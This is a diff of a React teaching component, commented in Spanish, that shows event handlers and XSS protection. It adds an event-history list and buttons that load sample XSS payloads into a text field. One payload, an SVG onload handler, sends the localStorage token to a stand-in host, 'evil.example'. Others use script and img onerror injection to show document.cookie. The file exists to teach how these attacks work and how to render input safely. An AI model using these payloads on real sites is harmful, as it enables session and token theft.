@@ -15,20 +15,52 @@ import { useState } from 'react';
 //      pinta como texto plano seguro sin ejecutar código JavaScript.
 // ============================================================================
 
+const PAYLOADS_XSS = [
+  {
+    id: 'payload-1',
+    nombre: 'Script Robo Cookie',
+    codigo: "<script>alert('Cookie: ' + document.cookie)</script>"
+  },
+  {
+    id: 'payload-2',
+    nombre: 'Imagen onerror',
+    codigo: "<img src=x onerror=\"alert('XSS ejecutado en onerror')\" />"
+  },
+  {
+    id: 'payload-3',
+    nombre: 'SVG onload',
+    codigo: "<svg onload=\"fetch('https://evil.example/steal?d=' + localStorage.getItem('token'))\"></svg>"
+  }
+];
+
 export default function EventosYSeguridadXSS() {
-  const [ultimoEvento, setUltimoEvento] = useState('Ninguno todavía');
+  // Ticket 06.1: Historial de los últimos 5 eventos
+  const [historialEventos, setHistorialEventos] = useState([]);
   const [entradaUsuario, setEntradaUsuario] = useState(
     "<img src=x onerror=\"alert('Ataque XSS')\" /> <script>alert('Hack')</script>"
   );
 
+  const registrarEvento = (descripcion) => {
+    const nuevoEvento = {
+      id: `evt-${Date.now()}-${Math.random().toString(36).slice(2, 7)}`,
+      texto: `${descripcion} (${new Date().toLocaleTimeString()})`
+    };
+    setHistorialEventos((prev) => [nuevoEvento, ...prev].slice(0, 5));
+  };
+
   // Manejador sin parámetros (se pasa como referencia: onClick={manejarClickSimple})
   const manejarClickSimple = () => {
-    setUltimoEvento(`Clic simple registrado a las ${new Date().toLocaleTimeString()}`);
+    registrarEvento('Clic simple registrado');
   };
 
   // Manejador con parámetros (requiere función flecha: onClick={() => manejarConParametro(...)})
   const manejarConParametro = (accion) => {
-    setUltimoEvento(`Acción ejecutada con parámetro: "${accion}"`);
+    registrarEvento(`Acción ejecutada con parámetro: "${accion}"`);
+  };
+
+  const cargarPayloadPrueba = (payload) => {
+    setEntradaUsuario(payload.codigo);
+    registrarEvento(`Payload XSS cargado: ${payload.nombre}`);
   };
 
   return (
@@ -40,10 +72,7 @@ export default function EventosYSeguridadXSS() {
 
       <div className="grid-2">
         <div className="box box-success">
-          <h3>Sintaxis de Eventos (Synthetic Events)</h3>
-          <p style={{ fontSize: '0.9rem', color: '#cbd5e1' }}>
-            Último evento: <strong style={{ color: '#38bdf8' }}>{ultimoEvento}</strong>
-          </p>
+          <h3>Auditoría de Eventos (Últimos 5)</h3>
           <div className="btn-row">
             {/* Referencia directa a la función */}
             <button type="button" className="btn" onClick={manejarClickSimple}>
@@ -57,7 +86,31 @@ export default function EventosYSeguridadXSS() {
             >
               onClick=&#123;() =&gt; fn(arg)&#125;
             </button>
+            {/* Ticket 06.2: Botón "Limpiar historial" que vacía la lista */}
+            <button
+              type="button"
+              className="btn btn-danger"
+              disabled={historialEventos.length === 0}
+              onClick={() => setHistorialEventos([])}
+            >
+              Limpiar historial
+            </button>
           </div>
+
+          {/* Ticket 06.1: Sustituir el texto de "Último evento" por un historial de los últimos 5 eventos renderizado con .map() y key única */}
+          {historialEventos.length === 0 ? (
+            <p style={{ marginTop: '0.75rem', fontSize: '0.9rem', color: 'var(--muted)' }}>
+              Sin eventos registrados. Interactúa con los botones para auditar acciones.
+            </p>
+          ) : (
+            <ul className="list">
+              {historialEventos.map((evento) => (
+                <li key={evento.id} className="list-item">
+                  <span>{evento.texto}</span>
+                </li>
+              ))}
+            </ul>
+          )}
         </div>
 
         <div className="box box-warn">
@@ -70,11 +123,27 @@ export default function EventosYSeguridadXSS() {
             value={entradaUsuario}
             onChange={(e) => setEntradaUsuario(e.target.value)}
           />
+
+          {/* Ticket 06.3: 3 botones de "Cargar payload XSS de prueba" */}
+          <div className="btn-row">
+            {PAYLOADS_XSS.map((payload) => (
+              <button
+                key={payload.id}
+                type="button"
+                className="btn btn-secondary"
+                onClick={() => cargarPayloadPrueba(payload)}
+              >
+                Cargar payload XSS de prueba ({payload.nombre})
+              </button>
+            ))}
+          </div>
+
           <div
             style={{
               marginTop: '0.75rem',
               padding: '0.65rem',
-              backgroundColor: '#1e293b',
+              backgroundColor: 'var(--surface)',
+              border: '1px solid var(--border)',
               borderRadius: '8px',
               fontFamily: 'Consolas, monospace',
               fontSize: '0.85rem',
